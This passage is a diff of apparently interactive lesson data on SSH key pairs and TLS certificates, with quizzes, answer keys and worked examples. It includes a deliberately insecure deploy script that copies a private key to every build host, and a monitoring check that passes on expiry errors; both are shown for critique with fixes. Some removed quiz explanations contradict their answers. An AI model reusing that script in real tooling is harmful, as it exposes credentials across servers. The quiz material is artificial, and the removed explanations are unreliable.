-            { q: "The artifact derives the public half from the private file with ssh-keygen -y. Can the reverse be done?", o: ["Yes — the pair is symmetric, so either file regenerates the other", "No — deriving the private key from the public half is computationally infeasible; that asymmetry is the design", "Yes, but only for ed25519 keys, not for RSA pairs", "Only with the fingerprint string shown at first connection"], a: 1, why: "The entire scheme rests on the public key revealing nothing usable about the private one; derivation runs one way only.", d: {"0":"Tempting because 'the pair is symmetric' echoes the word symmetric-key — but that term belongs to AES's single shared key, a different concept. Derivation here runs one way by mathematical design, not by tooling choice.","2":"Tempting because algorithms differ in many properties — but one-way derivation is common to BOTH RSA and Ed25519; it is the definition of the pair, not an algorithm quirk.","3":"Tempting because fingerprints look like key material — but a fingerprint is a short hash OF the public key, useful for comparison, useless for derivation. It carries far too little information to reconstruct anything."} },
-            { q: "A teammate answers 'yes' to the fingerprint prompt from the artifact while on hotel Wi-Fi. What risk did accepting introduce?", o: ["Their private key was transmitted to the server during the handshake", "An attacker presenting their own host key could be silently trusted — the fingerprint was never verified out-of-band", "ed25519 host keys cannot be spoofed, so the acceptance was harmless", "The known_hosts file was deleted, forcing regeneration of all keys"], a: 1, why: "TOFU means the first answer sets trust; without comparing the fingerprint through a second channel, a man-in-the-middle's key becomes 'the' server.", d: {"0":"Tempting because handshakes do transmit key material — but the CLIENT's private key never does; what crosses is the server's host key and signatures. Distinguish which side's secret the prompt was about.","2":"Tempting because it names the real attack — and it is correct in mechanism, but incomplete as an answer to 'what risk did accepting introduce' ONLY if you also note the acceptance was the trust decision; here it is the right answer precisely because TOFU plus no out-of-band check equals silent MITM trust.","3":"Tempting because known_hosts errors do scare people — but answering 'yes' appends an entry; it deletes nothing. The risk is in WHAT was appended, not in a deletion that never happened."} },
-            { q: "Why does SSH authenticate with asymmetric keys instead of transmitting a shared password?", o: ["Passwords are slower to hash than ed25519 signatures are to verify", "The private key never crosses the wire, so a captured session reveals nothing reusable", "Servers cannot store password hashes securely at scale", "The ssh2 protocol forbids password exchange during the handshake"], a: 1, why: "A signature proves possession without disclosing the secret; a password typed into a compromised session is captured in full.", d: {"0":"Tempting because hashing speed dominates password-storage debates — but SSH's advantage is not performance; a password typed into a compromised session is captured in full regardless of hash speed.","2":"This is the core property: possession proven by signature, secret never transmitted, capture reveals nothing reusable. Every other option compares costs; this one names the design.","3":"Tempting because password storage is a real problem — but servers hash passwords acceptably at any scale; the protocol's advantage is that no reusable secret crosses the wire at all."} },
-            {"q":"The deploy account's authorized_keys on db01 holds the team's public key, and the matching private key lives on one workstation at mode 600. An attacker who captures a full recorded session between them — every packet — wants to reuse the access. Combining this lesson with the earlier packet-capture lesson, what can the recording give them?","o":["The private key — a full session capture contains every credential exchanged during login","Nothing reusable for the key path — the private half never crossed the wire; the capture shows public halves and signatures only, which cannot be replayed to authenticate","The public key — which is enough to derive the private half offline","A valid password, because key-based sessions still transmit a fallback password during setup"],"a":1,"why":"SSH authentication signs a server challenge with the private key; the recording holds only public key material and one-time signatures, both already public or already spent. Replaying a signature fails because the next challenge differs — that challenge-response design is exactly why key auth beats a transmitted password.","d":{"0":"Tempting because 'full capture' sounds total — but the design's whole point is that the private half is never transmitted; the capture is complete and still contains no private key.","2":"Tempting because public keys feel like half the secret — but the one-way derivation from the earlier ssh-keygen discussion runs private-to-public only; holding the public half derives nothing.","3":"Tempting because passwords do exist on some hosts — but nothing in the scenario says a fallback is enabled, and key-based setup transmits no password by design. Do not import a mechanism the scenario never mentioned."}},
-          ],
+          "practice": {
+            "worked": "Look at the artifact: 'ssh-keygen -y -f ~/.ssh/db01_key' prints the public key from the private key file. Step 1: That works because the relationship is one-way from private to public. Step 2: Someone who only sees the public key in authorized_keys cannot compute db01_key. Result: sharing the public key is safe; losing the private key is a compromise.",
+            "step2": "While on hotel Wi-Fi, a teammate connects to a server via SSH, sees an unfamiliar host key fingerprint prompt, and types 'yes' without checking. What attack did they just allow if the Wi-Fi is hostile?",
+            "step2sol": "A Man-in-the-Middle (MitM) attack. An attacker on the Wi-Fi could impersonate the server with their own host key, and typing 'yes' tells SSH to trust it silently.",
+            "step3": "Why is SSH key authentication safer against network eavesdropping than SSH password authentication?",
+            "step3sol": "Because the private key never leaves your computer or crosses the network. Even if someone captures the login traffic, they get nothing reusable.",
+            "blank": "In two sentences, explain how HTTPS combines asymmetric and symmetric encryption so connections are both safe to start and fast to run."
+          },
+          "critique": {
+            "brief": "Someone wrote a deployment script to push a CI SSH key to all build servers. Spot the catastrophic mistake.",
+            "code": "#!/bin/sh\n# deploy CI key to all build hosts\nfor h in $(cat hosts.txt); do\n  ssh $h \"mkdir -p ~/.ssh && chmod 700 ~/.ssh\"\n  scp id_rsa id_rsa.pub $h:~/.ssh/\ndone",
+            "fix": "The script copies id_rsa (the PRIVATE key!) to every build host. If any single build host is compromised, the attacker steals the private key and can log into every other server that trusts it. Fix: only append id_rsa.pub into ~/.ssh/authorized_keys (for example using ssh-copy-id), and keep id_rsa strictly on the CI runner."
+          },
+          "intro": "<p><strong>Asymmetric encryption</strong> (also called public-key crypto, like <strong>RSA</strong> or <strong>Ed25519</strong>) uses a mathematically linked <strong>key pair</strong>: a <strong>public key</strong> you can share freely, and a <strong>private key</strong> that never leaves your machine. It solves the shared-key problem and powers SSH logins, digital signatures, and TLS handshakes.</p>",
+          "explain": "<div class=\"explain\"><h4>Public key vs. private key</h4><ul><li><strong>Public key</strong> (<code>id_ed25519.pub</code>): safe to share, copy to servers (<code>~/.ssh/authorized_keys</code>), or publish openly.</li><li><strong>Private key</strong> (<code>id_ed25519</code>): strictly secret, kept on your client with <code>chmod 600</code>, ideally protected by a passphrase. You can derive the public key from the private key (<code>ssh-keygen -y</code>), but you <strong>cannot</strong> reverse-calculate the private key from the public key.</li></ul><h4>Two jobs of a key pair</h4><ul><li><strong>Encryption / key exchange</strong>: encrypt with the recipient's <strong>public</strong> key so only their <strong>private</strong> key can decrypt it (or use Diffie-Hellman / ECDHE to agree on a shared session key).</li><li><strong>Digital signatures / SSH auth</strong>: sign a challenge with your <strong>private</strong> key so anyone with your <strong>public</strong> key can verify it really came from you, without your private key ever crossing the network.</li></ul><h4>Common traps</h4><ul><li>Never copy a private key (<code>id_rsa</code>) onto target servers; only copy the <code>.pub</code> file into <code>authorized_keys</code>.</li><li>Blindly typing 'yes' to an unknown SSH host key fingerprint on public Wi-Fi opens you up to a Man-in-the-Middle (MitM) attack.</li></ul></div>",
+          "simple": {
+            "title": "Share one, keep one",
+            "svg": "<svg viewBox=\"0 0 720 140\" xmlns=\"http://www.w3.org/2000/svg\"><rect x=\"80\" y=\"45\" width=\"260\" height=\"50\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"210\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"14\">PUBLIC KEY</text><rect x=\"420\" y=\"45\" width=\"260\" height=\"50\" fill=\"none\" stroke=\"hsl(142 76% 36%)\"/><text x=\"550\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(142 76% 36%)\" font-family=\"monospace\" font-size=\"14\">PRIVATE KEY</text></svg>"
+          },
+          "artifact": {
+            "caption": "ssh key pair + first connection to db01",
+            "type": "terminal",
+            "body": "$ ssh-keygen -t ed25519 -f ~/.ssh/db01_key -N ''\nGenerating public/private ed25519 key pair.\n$ ssh-keygen -y -f ~/.ssh/db01_key        <span class=\"cm\"># derive the public half</span>\nssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIB... deploy@workstation\n$ ssh -i ~/.ssh/db01_key deploy@db01\n<span class=\"hl\">The authenticity of host 'db01' can't be established. ED25519 key fingerprint is SHA256:t3F+...</span>\nAre you sure you want to continue connecting (yes/no)?",
+            "notes": "<p><span class=\"an\">Read</span>Two key checks in one transcript: the client proves itself to the server by signing a challenge with the <strong>private</strong> key, which is never transmitted. Meanwhile the server presents an ed25519 host key the client has never seen: the prompt asks you to trust an unseen fingerprint, and accepting it blindly is the known weakness (TOFU) a man-in-the-middle exploits.</p>"
+          },
+          "diagram": {
+            "title": "Agreeing on a secret without sending it",
+            "svg": "<svg viewBox=\"0 0 720 180\" role=\"img\" xmlns=\"http://www.w3.org/2000/svg\"><rect x=\"40\" y=\"60\" width=\"170\" height=\"56\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"125\" y=\"84\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"12\">deploy@workstation</text><text x=\"125\" y=\"102\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">private key stays here</text><rect x=\"510\" y=\"60\" width=\"170\" height=\"56\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"595\" y=\"84\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"12\">db01</text><text x=\"595\" y=\"102\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">host key + challenge</text><line x1=\"210\" y1=\"80\" x2=\"510\" y2=\"80\" stroke=\"hsl(142 76% 36%)\"/><polygon points=\"510,80 500,75 500,85\" fill=\"hsl(142 76% 36%)\"/><text x=\"360\" y=\"70\" text-anchor=\"middle\" fill=\"hsl(142 76% 36%)\" font-family=\"monospace\" font-size=\"11\">public halves + signatures only</text><rect x=\"250\" y=\"120\" width=\"220\" height=\"40\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"360\" y=\"145\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">both sides derive the same session key</text></svg>"
+          },
+          "recall": "Public key = share freely (.pub). Private key = never leaves your machine (chmod 600). Asymmetric solves key exchange and signing; symmetric encrypts the bulk data.",
+          "quiz": [
+            {
+              "q": "The artifact derives the public key from the private key using 'ssh-keygen -y'. Can you do the reverse and derive the private key from the public key?",
+              "o": [
+                "Yes, by passing the -r flag to ssh-keygen",
+                "No: computing the private key from the public key is mathematically infeasible",
+                "Yes, if you know the server's IP address",
+                "Only for Ed25519 keys, not RSA keys"
+              ],
+              "a": 1,
+              "why": "Asymmetric crypto relies on one-way math: going from private to public is easy, while going backwards is infeasible.",
+              "d": {
+                "0": "No tool or flag can reverse a secure public key back into its private key.",
+                "2": "An IP address has no mathematical link to an SSH key pair.",
+                "3": "Both RSA and Ed25519 are designed so the private key cannot be derived from the public key."
+              }
+            },
+            {
+              "q": "On hotel Wi-Fi, a teammate types 'yes' to an unknown SSH host key fingerprint without verifying it. What risk did they accept?",
+              "o": [
+                "Their private key was immediately emailed to the hotel",
+                "A Man-in-the-Middle attacker presenting a fake host key could be silently trusted",
+                "SSH automatically downgraded to unencrypted Telnet",
+                "The server's firewall will ban their IP"
+              ],
+              "a": 1,
+              "why": "The host key fingerprint is how you verify you are talking to the real server and not an attacker intercepting the connection.",
+              "d": {
+                "0": "SSH does not send your private key over the wire, even to a rogue server.",
+                "2": "SSH never downgrades to Telnet.",
+                "3": "Accepting a fingerprint is a client-side trust decision and does not trigger a server firewall ban."
+              }
+            },
+            {
+              "q": "Why does SSH key authentication protect better against stolen login sessions than password authentication?",
+              "o": [
+                "SSH keys are shorter than passwords",
+                "The private key never crosses the network, so capturing the login gives an attacker nothing reusable",
+                "Servers cannot store password hashes on Linux",
+                "Passwords only work on port 2222"
+              ],
+              "a": 1,
+              "why": "With SSH keys, your client signs a one-time challenge locally using the private key; the secret itself never leaves your machine.",
+              "d": {
+                "0": "Cryptographic keys are much longer and higher-entropy than passwords.",
+                "2": "Linux stores password hashes in /etc/shadow, so storage is not the reason.",
+                "3": "Port numbers do not determine whether passwords or keys work."
+              }
+            },
+            {
+              "q": "deploy's authorized_keys on db01 holds the team's public key, and the private key stays on a workstation. If an attacker captures the raw SSH handshake on the wire, what reusable credential did they steal?",
+              "o": [
+                "The private key",
+                "Nothing reusable for key auth: the private key never crossed the wire, and the signed challenge was one-time",
+                "The root password hash from /etc/shadow",
+                "The server's authorized_keys file"
+              ],
+              "a": 1,
+              "why": "Because the private key never leaves the workstation and each login signs a fresh session challenge, captured handshake packets cannot be replayed.",
+              "d": {
+                "0": "The private key stays strictly on the client machine.",
+                "2": "/etc/shadow is never transmitted during an SSH handshake.",
+                "3": "Even if someone had the public key from authorized_keys, a public key cannot be used to authenticate."
+              }
+            }
+          ]
         },
         {
-          id: "pki", title: "PKI, certificates & TLS basics", mins: 12,
-          puzzle: {"q":"A monitoring check on shop.example.com has been green for months. It greps s_client output for the word 'Verification'. Today browsers block the site, and the check is still green:\nVerification error: certificate has expired\nWhy did the check pass while users saw failure?","hint":"Read the check's logic, not the certificate: what does grepping FOR a word prove when the word also appears in error lines?","answer":"The check matches the error line too — 'Verification error: certificate has expired' contains the very string it asserts on, so failure prints a pass. Asserting on a keyword without asserting on its polarity (OK versus error) is the bug. This lesson reads the whole s_client output — issuer, dates, and the verification result's actual verdict."},
-          analogy: {"model":"A certificate chain is a passport checked at a border: the photo and name are your identity, the issuing country's stamp is the CA signature, and the expiry date is printed on the same page. The border officer trusts the ISSUER, not your claim about yourself.","breaks":"Passports are verified once, in person, at one desk; TLS clients re-verify the whole chain on every connection, automatically, in milliseconds. And no passport officer accepts an expired document because 'the connection was established' — the analogy fails exactly where s_client's CONNECTION ESTABLISHED line tempts people to skip the date check."},
-          practice: {"worked":"The artifact: TLSv1.3 negotiated, issuer CN=R3 O=Let's Encrypt, 'Not after: Apr 2 12:00:00 2026 GMT', and 'Verification error: certificate has expired' — with today being May 12. Narrate the read: (1) The chain is healthy — a recognized CA issued it, and the handshake completed. (2) The dates: Not after is six weeks past today — the validity window is the failure. (3) Connection established is not certificate valid: the TLS layer will happily talk to anyone; verification is the client's separate judgment. Signal: read all four lines and name which one fails before proposing any fix.","step2":"Now the operations case: the team adopts Let's Encrypt with 90-day certificates. The failure mode (expiry) is already named. Complete only the final step: state the two things ACME automation must do besides obtaining the renewal, and the single alert that catches the outage before users do.","step2sol":"It must deploy the renewed certificate to the service (the web server or load balancer) and reload or restart it — a renewed file nobody loads changes nothing. The alert: a daily expiry check asserting 'Not after' is more than N days out, or an alert on the ACME renewal job's failure — fired well before the 90-day window closes.","step3":"Half-done: you have decided the expiry was the fault and renewal must be automated. Finish the runbook item: write the exact verification command after renewal, the one output line that must change, and the second check that proves the running SERVICE now presents the new certificate rather than the old file on disk.","step3sol":"Run: openssl s_client -connect shop.example.com:443 -brief </dev/null. 'Not after' must show a date beyond today. The second check proves the live endpoint — s_client talks to the running service, not the file — so a passing fresh date on port 443 is itself the proof that the new certificate was loaded; if it still shows April, the reload never happened.","blank":"You inherit a small fleet: three public names on one load balancer, certificates renewed by a cron script nobody owns. Write the monitoring plan: the exact s_client invocation per name, the assertion (not a grep-for-a-word) that distinguishes valid from expired, the renewal-failure alert, and the runbook step that catches the 'renewed on disk, never loaded' failure class."},
-          critique: {"brief":"A teammate wrote this monitoring check for certificate expiry. It will stay green through the next outage it was built to catch.","code":"# cert-expiry-check.sh\nif openssl s_client -connect shop.example.com:443 </dev/null 2>/dev/null |\n   grep -q 'Verification'; then\n  echo OK\nelse\n  echo FAIL\nfi\n# note: \"if the verification section is present, the cert is verified\"","fix":"The flaw: the grep asserts on the PRESENCE of the word, but the failure line — 'Verification error: certificate has expired' — contains it too, so expired certificates print OK. The assumption that broke it: the field's existence implies a passing verdict. Fix: assert on the verdict's polarity — grep -q 'Verification error' and fail (invert the logic), or parse the verification return code, or compute days-until-expiry from the 'Not after' date and alert under a threshold."},
-          intro: `<p>TLS answers 'who are you, really' with certificates: a certificate authority signs your public key, clients trust the CA, and the chain closes. <code>openssl s_client -brief</code> exposes that chain — issuer, dates, verification result — and is the fastest way to debug the most common TLS outage: expiry.</p>`,
-          explain: `<div class="explain"><h4>What PKI is for</h4><p>Asymmetric keys have a gap: a public key proves nothing about whose it is. PKI closes that with certificates. An X.509 certificate binds an identity — a name such as shop.example.com, carried in the subject and SAN fields — to a public key, validity dates, and usage flags, and a certificate authority signs that binding. Clients already trust a set of CA roots in the browser and OS trust store, so trust flows down the chain: root CA signs an intermediate, the intermediate signs your leaf certificate. Verify the whole chain, or trust means nothing.</p><h4>How TLS uses it</h4><p>During the handshake the server presents its certificate chain. The client verifies the signature back to a trusted root, that today falls between Not before and Not after, that the certificate name matches the host you connected to, and that key usage permits the purpose. Key exchange and symmetric encryption then take over. openssl s_client -connect host:443 -brief compresses all of it into a few lines — protocol, ciphersuite, subject, issuer, dates, and a verification result — which makes it the fastest tool for the most common TLS outage: expiry.</p><h4>Operations: expiry, ACME, self-signing</h4><ul><li>Short-lived certificates, 90 days for Let's Encrypt, demand automation: the ACME protocol renews after a domain-control challenge and reloads the service. Run it, monitor it, and alert on renewal failure.</li><li>Self-signed certificates move the trust problem rather than solve it: browsers trust CAs, not the server's own claim, so the warning persists unless the certificate is installed as a trusted root — acceptable for documented internal labs, never a production fix.</li><li>Name mismatches and missing SAN entries are the second-most-common failure: one certificate covers exactly the names listed in its SAN field.</li></ul><h4>Pitfalls and exam traps</h4><ul><li>Connection established is not certificate valid — s_client connects first and reports verification after; a check that greps for the word Verification matches the error line too.</li><li>Expired chain, wrong name, untrusted root, and revocation are distinct failures with distinct fixes; read which one the tool actually reports.</li><li>The CA vouches for the binding and never sees your private key — any process that asks you to send the private key for signing is the trap.</li></ul></div>`,
-          simple: { title: "Chain of vouching", svg: `<svg viewBox="0 0 720 140" xmlns="http://www.w3.org/2000/svg"><rect x="40" y="40" width="190" height="60" fill="none" stroke="hsl(217 32% 30%)"/><text x="135" y="76" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="14">CA ROOT</text><rect x="265" y="40" width="190" height="60" fill="none" stroke="hsl(142 76% 36%)"/><text x="360" y="76" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="14">CERTIFICATE</text><rect x="490" y="40" width="190" height="60" fill="none" stroke="hsl(217 32% 30%)"/><text x="585" y="76" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="14">CLIENT</text></svg>` },
-          artifact: {
-            caption: "openssl s_client -connect shop.example.com:443 -brief",
-            type: "terminal",
-            body: `$ date\nTue May 12 09:00:00 UTC 2026\n$ openssl s_client -connect shop.example.com:443 -brief &lt;/dev/null\nCONNECTION ESTABLISHED\nProtocol version: TLSv1.3\nCiphersuite: TLS_AES_256_GCM_SHA384\nPeer certificate:\n subject  CN=shop.example.com\n issuer   CN=R3, O=Let's Encrypt\n<span class="err"> Not after: Apr  2 12:00:00 2026 GMT</span>\n<span class="hl"> Verification error: certificate has expired</span>`,
-            notes: `<p><span class="an">Read</span>The chain itself is healthy — Let's Encrypt's R3 issued it and TLS 1.3 negotiated cleanly — but <strong>Not after</strong> is six weeks past today's date, so verification fails. Expiry is the single most common TLS outage, which is why automated renewal (ACME) exists.</p>`,
+          "id": "pki",
+          "title": "PKI, certificates & TLS basics",
+          "mins": 12,
+          "puzzle": {
+            "q": "A monitoring script for shop.example.com stayed green for months because it grepped openssl s_client output for the word 'Verification'. Today, browsers suddenly blocked the site with a certificate error. Why did the script stay green?",
+            "hint": "Look closely at what openssl prints when a certificate fails: 'Verification error: certificate has expired'.",
+            "answer": "The word 'Verification' appears in BOTH 'Verification: OK' and 'Verification error: certificate has expired'! Grepping for just 'Verification' matched the error line and falsely reported OK."
           },
-          recall: `A cert binds a name to a public key, vouched for by a CA chain. s_client -brief shows issuer, dates, verification. Expired 'Not after' = failed verification, even though the connection still establishes.`,
-          quiz: [
-            { q: "Browsers block shop.example.com with a certificate warning. Using the artifact, what is the actual fault?", o: ["The CA is untrusted — Let's Encrypt roots are missing from the store", "The certificate passed its Not after date six weeks ago — renew it", "TLS 1.3 was negotiated, but the server disabled it mid-handshake", "The ciphersuite AES-256-GCM is deprecated and rejected by clients"], a: 1, why: "Issuer and protocol lines are healthy; the only failure is the validity window ending before today's date.", d: {"0":"Tempting because the issuer is a real CA — but the artifact's verification line names expiry, not trust: Let's Encrypt roots are in every browser store. Read which line actually carries the word 'error'.","2":"Tempting because mid-handshake failures do happen — but the protocol line shows TLSv1.3 negotiated cleanly; nothing was disabled. The failure is dated, literally, on the certificate.","3":"Tempting because ciphersuite names invite deprecation fears — but TLS_AES_256_GCM_SHA384 is a current, strong suite. The only failing field in the output is a date."} },
-            { q: "A developer proposes 'self-sign the certificate, the warning goes away.' Why does that not fix the trust problem?", o: ["Self-signed certificates always expire faster than CA-issued ones", "Browsers trust CAs, not the server's own claim — a self-signed chain has no trusted issuer to verify against", "Self-signing disables TLS 1.3 negotiation on most stacks", "The SAN field cannot carry a name on a self-signed certificate"], a: 1, why: "Trust flows from a chain to a root the client already holds; a self-signed cert vouches for itself, which is precisely what clients refuse to accept.", d: {"0":"Tempting because self-signed certificates DO expire — but lifetime is chosen by the issuer, whoever that is; the trust failure is structural, not temporal.","2":"This names the mechanism exactly: trust flows from a chain to a root the client already holds, and a self-signed certificate vouches for itself — precisely what clients refuse.","3":"Tempting because protocol behavior varies — but self-signing is a trust-store question, not a negotiation question; TLS 1.3 works identically with self-signed certificates."} },
-            { q: "A monitoring check reports 'certificate healthy' because it greps for the string 'Verification' in s_client output. What does it miss in this artifact?", o: ["Nothing — any Verification line proves the date was valid", "The check matches the error line too — 'Verification error: certificate has expired' contains the string and passes", "It misses the ciphersuite strength reported above the certificate", "It misses the SAN entries for the other hostnames on the cert"], a: 1, why: "Grep-for-a-word checks pass on failures that mention the word; the check must assert on the OK/absence-of-error case specifically.", d: {"0":"Tempting because grep-for-a-word feels like validation — but the artifact's error line contains the word too. A check that passes on failure output is worse than no check.","2":"This is the polarity bug: the check matches the error line and reports OK. The fix is asserting on the error's absence or the OK case specifically.","3":"Tempting because ciphersuite strength matters elsewhere — but the check's target is verification, and the missed signal is in the verification line it claims to read. The SAN entries are a different, real-but-secondary gap."} },
-            {"q":"A developer argues: 'The certificate says CN=shop.example.com and DNS resolves shop.example.com to this server — so the server's identity is fully verified.' Reusing the identification/authentication distinction from the fundamentals module, what does the argument conflate?","o":["Nothing — certificate name plus DNS resolution is the standard identity proof","It conflates two different verifications: DNS only delivers a published claim about a name-to-address mapping (identification), while the certificate's CA chain is what authenticates the server — and the name match merely binds one to the other","It has the direction backwards: DNS authenticates the server to the certificate, not the reverse","Certificates verify clients, not servers, so the server side is unverified either way"],"a":1,"why":"DNS is the identification layer — a published, spoofable mapping; the CA chain is the authentication layer — cryptographic proof that the holder of this key is the party the CA vouched for. The CN or SAN match ties the two layers together; it does not let either substitute for the other. Cache poisoning works precisely because a DNS answer alone never proves identity.","d":{"0":"Tempting because name-matching IS part of real verification — but only as the binding step after chain validation; DNS resolution itself proves nothing. Drop either layer and the proof collapses.","2":"Tempting because both systems speak in names — but direction does not rescue the claim: a lookup in either direction is a published mapping, never a proof of the responder's identity.","3":"Tempting because client certificates exist and are less famous — but TLS servers present certificates on every handshake; server authentication is the primary case the lesson's artifact shows."}},
-          ],
-        },
+          "analogy": {
+            "model": "Think of a TLS certificate like a passport at border control: your name and photo are the domain and public key, the government seal is the trusted CA signature, and the expiration date is the 'Not after' field.",
+            "breaks": "If a passport expires, it does not mean someone stole your identity, just that the document is no longer valid. Still, browsers must refuse expired certs because a stolen old cert could otherwise be abused forever."
+          },
+          "practice": {
+            "worked": "Look at the artifact's openssl s_client output: today is May 12 2026, and the certificate shows 'Not after: Apr 2 2026' and 'Verification error: certificate has expired'. Step 1: The CA (Let's Encrypt R3) is trusted. Step 2: The date check failed six weeks ago. Fix: renew and reload the TLS certificate (and automate renewal).",
+            "step2": "A developer suggests, 'Just self-sign a new cert for shop.example.com to make the warning go away.' Why will that fail for real visitors?",
+            "step2sol": "Browsers only trust certificates signed by a trusted CA in their trust store. A self-signed certificate is just the server vouching for itself, so browsers still show a security warning.",
+            "step3": "Look at why the monitoring script failed when it ran 'grep -q Verification'. What exact string should it check for instead?",
+            "step3sol": "It should check for 'Verification: OK' (and also check certificate expiry dates with openssl x509 -checkend so it alerts weeks before expiration).",
+            "blank": "List the three things a browser checks on a website's TLS certificate before showing the padlock, in one short bullet each."
+          },
+          "critique": {
+            "brief": "Someone wrote a shell script to alert if shop.example.com's TLS certificate breaks. Spot the logic bug.",
+            "code": "# cert-expiry-check.sh\nif openssl s_client -connect shop.example.com:443 </dev/null 2>/dev/null |\n   grep -q 'Verification'; then\n  echo OK\nelse\n  echo ALERT\nfi",
+            "fix": "When a certificate expires, OpenSSL prints 'Verification error: certificate has expired', which still contains the word 'Verification' and makes the script print OK! Fix: match the exact line 'Verification: OK' (and add a date check with openssl x509 -checkend 1209600 to warn 14 days before expiry)."
+          },
+          "intro": "<p>How does your browser know <code>shop.example.com</code> is really the shop and not an imposter? Through <strong>PKI</strong> (Public Key Infrastructure): trusted <strong>Certificate Authorities (CAs)</strong> digitally sign <strong>TLS certificates</strong> that bind a domain name to a public key, with a strict expiration date. Checking a cert with <code>openssl s_client</code> quickly reveals expired or untrusted chains.</p>",
+          "explain": "<div class=\"explain\"><h4>How a browser trusts a website (Chain of Trust)</h4><ol><li>The site sends its <strong>leaf certificate</strong> (issued for <code>shop.example.com</code>) plus any <strong>intermediate CA</strong> certificates.</li><li>Your browser checks whether the chain leads up to a <strong>Root CA</strong> already built into your OS/browser trust store (like Let's Encrypt or DigiCert).</li><li>Your browser also checks three things: the <strong>domain name</strong> matches (in the SAN/CN field), the current date is within <strong>Not before / Not after</strong>, and the certificate has not been <strong>revoked</strong>.</li></ol><h4>Why self-signed certificates trigger warnings</h4><p>Anyone can generate a self-signed certificate claiming to be <code>shop.example.com</code>. Because no trusted CA signed it, browsers cannot verify who created it and block the connection with a warning.</p><h4>Common traps</h4><ul><li>A valid DNS record and a valid TLS certificate are two different checks. DNS gives you an IP; TLS proves the server owns the domain's private key.</li><li>If a site 'works internally' but browsers warn externally, internal clients are often skipping certificate verification rather than seeing a valid cert.</li></ul></div>",
+          "simple": {
+            "title": "Chain of vouching",
+            "svg": "<svg viewBox=\"0 0 720 140\" xmlns=\"http://www.w3.org/2000/svg\"><rect x=\"40\" y=\"40\" width=\"190\" height=\"60\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"135\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"14\">CA ROOT</text><rect x=\"265\" y=\"40\" width=\"190\" height=\"60\" fill=\"none\" stroke=\"hsl(142 76% 36%)\"/><text x=\"360\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(142 76% 36%)\" font-family=\"monospace\" font-size=\"14\">CERTIFICATE</text><rect x=\"490\" y=\"40\" width=\"190\" height=\"60\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"585\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"14\">CLIENT</text></svg>"
+          },
+          "artifact": {
+            "caption": "openssl s_client -connect shop.example.com:443 -brief",
+            "type": "terminal",
+            "body": "$ date\nTue May 12 09:00:00 UTC 2026\n$ openssl s_client -connect shop.example.com:443 -brief &lt;/dev/null\nCONNECTION ESTABLISHED\nProtocol version: TLSv1.3\nCiphersuite: TLS_AES_256_GCM_SHA384\nPeer certificate:\n subject  CN=shop.example.com\n issuer   CN=R3, O=Let's Encrypt\n<span class=\"err\"> Not after: Apr  2 12:00:00 2026 GMT</span>\n<span class=\"hl\"> Verification error: certificate has expired</span>",
+            "notes": "<p><span class=\"an\">Read</span>The chain itself is healthy: Let's Encrypt's R3 issued it and TLS 1.3 negotiated cleanly: but <strong>Not after</strong> is six weeks past today's date, so verification fails. Expiry is the single most common TLS outage, which is why automated renewal (ACME) exists.</p>"
+          },
+          "recall": "PKI binds a domain to a public key via a trusted CA chain. Browsers check: trusted CA, matching domain, valid dates, and not revoked.",
+          "quiz": [
+            {
+              "q": "Browsers block shop.example.com with a certificate error. Based on the artifact (today is May 12, 2026), what is the exact fault?",
+              "o": [
+                "TLS 1.3 is not supported by modern browsers",
+                "The certificate expired on Apr 2, 2026 (six weeks ago) and needs renewal",
+                "Let's Encrypt is not a real Certificate Authority",
+                "Port 443 is closed on the server"
+              ],
+              "a": 1,
+              "why": "The artifact explicitly shows 'Not after: Apr 2 2026' and 'Verification error: certificate has expired'.",
+              "d": {
+                "0": "TLS 1.3 is the current modern standard supported by all major browsers.",
+                "2": "Let's Encrypt (R3) is a widely trusted public CA.",
+                "3": "The artifact says 'CONNECTION ESTABLISHED', proving port 443 is open."
+              }
+            },
+            {
+              "q": "A developer says, 'Let's just self-sign the certificate so the browser warning goes away.' Why does that not work?",
+              "o": [
+                "Self-signed certificates cannot use TLS 1.3",
+                "Browsers trust Certificate Authorities in their trust store, not a server vouching for itself",
+                "Self-signed certificates expire after 24 hours",
+                "Self-signed certificates disable encryption completely"
+              ],
+              "a": 1,
+              "why": "Without a signature from a trusted CA, a visitor's browser has no way to tell a real server from an attacker's fake server.",
+              "d": {
+                "0": "Self-signed certs can speak TLS 1.3; the issue is trust, not protocol version.",
+                "2": "You can set any expiry date on a self-signed cert, yet browsers still untrust it.",
+                "3": "Self-signed certs still encrypt traffic, but they fail authentication so MitM attackers can intercept it."
+              }
+            },
+            {
+              "q": "Why did the monitoring script report 'OK' even after the certificate expired?",
+              "o": [
+                "OpenSSL caches old certificates for 60 days",
+                "It grepped for 'Verification', which also matches 'Verification error: certificate has expired'",
+                "The script connected to port 80 instead of port 443",
+                "It forgot to check the cipher suite strength"
+              ],
+              "a": 1,
+              "why": "Searching for the broad word 'Verification' matches both success ('Verification: OK') and failure ('Verification error: ...').",
+              "d": {
+                "0": "openssl s_client makes a live connection and does not cache old certs.",
+                "2": "The script explicitly connects to shop.example.com:443.",
